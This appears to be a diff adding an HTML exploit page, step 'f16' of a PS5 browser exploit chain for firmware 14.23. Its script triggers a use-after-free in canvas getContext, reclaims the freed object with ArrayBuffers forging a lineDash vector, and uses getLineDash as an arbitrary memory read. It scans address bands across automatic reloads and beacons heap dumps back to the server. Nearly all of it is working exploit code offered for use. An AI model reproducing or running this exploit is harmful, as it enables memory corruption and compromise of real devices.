@@ -1,0 +1,125 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>f16 — forged lineDash mapped-address scan on 14.23</title>
+<style>
+  html, body { margin: 0; background: #0b0f14; color: #c8e6c9; font: 13px/1.5 ui-monospace, Menlo, Consolas, monospace; }
+  #wrap { padding: 12px; }
+  button { font: inherit; padding: 10px 22px; background: #063; color: #cfc; border: 1px solid #0a6; border-radius: 6px; }
+  pre { white-space: pre-wrap; word-break: break-word; }
+</style>
+</head>
+<body>
+<div id="wrap">
+  <h2>f16 — mapped-address oracle via AB(768) reclaim + forged lineDash Vector</h2>
+  <p>Step 2 after f15 confirmed AB reclaim. One candidate per load: UAF →
+     200×AB(768) with +168 = candidate, cap=1, size=1 → read getLineDash.
+     Mapped candidate → F16-HIT with the doubles at that address (heap dump);
+     unmapped → SEGV, cursor (localStorage, advanced BEFORE the read) resumes at
+     the next candidate after the PS5 reload. Internal consistency: outcomes must
+     VARY across candidates — uniform all-SEGV or all-safe means the +168 offset
+     is wrong for 14.23 (degenerate oracle), not that the bands are empty.
+     Bands = gl0ry 14.10/14.20 observations. ~1.2 s reload cadence; unattended.</p>
+  <button id="run" type="button">RUN f16 (resume from cursor)</button>
+  <pre id="out">idle</pre>
+</div>
+<script>
+'use strict';
+var KEY = 'f16_scan';
+var out = document.getElementById('out');
+function B(s) {
+  try { new Image().src = '/beacon/F16-' + encodeURIComponent(String(s).slice(0, 400)) + '?d=' + Date.now(); } catch (e) {}
+  out.textContent += s + '\n';
+}
+function load() { try { return JSON.parse(localStorage.getItem(KEY) || '{}'); } catch (e) { return {}; } }
+function save(o) { try { localStorage.setItem(KEY, JSON.stringify(o)); } catch (e) {} }
+function setU64(dv, off, lo, hi) { dv.setUint32(off, lo, true); dv.setUint32(off + 4, hi, true); }
+function hex(a) { return '0x' + a.toString(16); }
+
+var BANDS = [
+  { tag: 'heap-observed-1410', start: 0x1000000000n, end: 0x1010000000n, step: 0x1000000n },
+  { tag: 'module-observed-1410', start: 0x800000000n, end: 0x840000000n, step: 0x1000000n },
+  { tag: 'heap-mmap', start: 0x100000000n, end: 0x400000000n, step: 0x4000000n },
+  { tag: 'sprx-load', start: 0x500000000n, end: 0x2000000000n, step: 0x10000000n },
+];
+function buildList() {
+  var out2 = [], seen = {};
+  for (var b = 0; b < BANDS.length; b++) {
+    var band = BANDS[b];
+    for (var a = band.start; a < band.end; a += band.step) {
+      var k = a.toString();
+      if (seen[k]) continue;
+      seen[k] = 1;
+      out2.push({ addr: a, tag: band.tag });
+    }
+  }
+  return out2;
+}
+var LIST = buildList();
+
+function run() {
+  out.textContent = '';
+  var q = new URLSearchParams(location.search);
+  var st = load();
+  if (q.get('reset')) {
+    st = {};
+    save(st);
+    try { history.replaceState(null, '', location.pathname); } catch (e) {}
+    B('F16-RESET');
+  }
+  var cursor = st.cursor || 0;
+  if (cursor >= LIST.length) { B('F16-EXHAUSTED ' + LIST.length); return; }
+  var entry = LIST[cursor];
+  // crash-safe advance BEFORE the deref
+  st.cursor = cursor + 1;
+  save(st);
+  B('F16-SCAN ' + cursor + '/' + LIST.length + ' ' + hex(entry.addr) + ' ' + entry.tag);
+
+  /* trigger: f11 desync spelling */
+  var c = document.createElement('canvas');
+  c.width = 1; c.height = 1;
+  var inner = null, runs = 0;
+  var opts = {};
+  Object.defineProperty(opts, 'desynchronized', {
+    configurable: true,
+    get: function () {
+      runs++;
+      if (runs === 1) inner = c.getContext('2d');
+      return false;
+    }
+  });
+  var outer = null;
+  try { outer = c.getContext('2d', opts); } catch (e) { outer = null; }
+  if (!inner || outer === inner) { B('F16-NO-UAF at ' + cursor); schedule(); return; }
+
+  /* reclaim + forge */
+  for (var f = 0; f < 600; f++) new ArrayBuffer(16);
+  var abs = [];
+  for (var i = 0; i < 200; i++) {
+    var ab = new ArrayBuffer(768);
+    var dv = new DataView(ab);
+    setU64(dv, 168, Number(entry.addr & 0xffffffffn), Number((entry.addr >> 32n) & 0xffffffffn));
+    dv.setUint32(176, 1, true);
+    dv.setUint32(180, 1, true);
+    abs.push(ab);
+  }
+
+  /* the oracle read */
+  var dash = null, err = null;
+  try { dash = inner.getLineDash(); } catch (e) { err = String(e).slice(0, 120); }
+  B('F16-HIT ' + cursor + ' ' + hex(entry.addr) + ' ' + entry.tag + ' ' +
+    JSON.stringify({ dash: dash ? dash.slice(0, 8) : null, err: err }));
+  schedule();
+}
+function schedule() {
+  var q = new URLSearchParams(location.search);
+  if (q.get('once')) return;
+  setTimeout(function () { try { location.reload(); } catch (e) {} }, 1200);
+}
+document.getElementById('run').addEventListener('click', run);
+B('F16-READY list=' + LIST.length);
+</script>
+</body>
+</html>
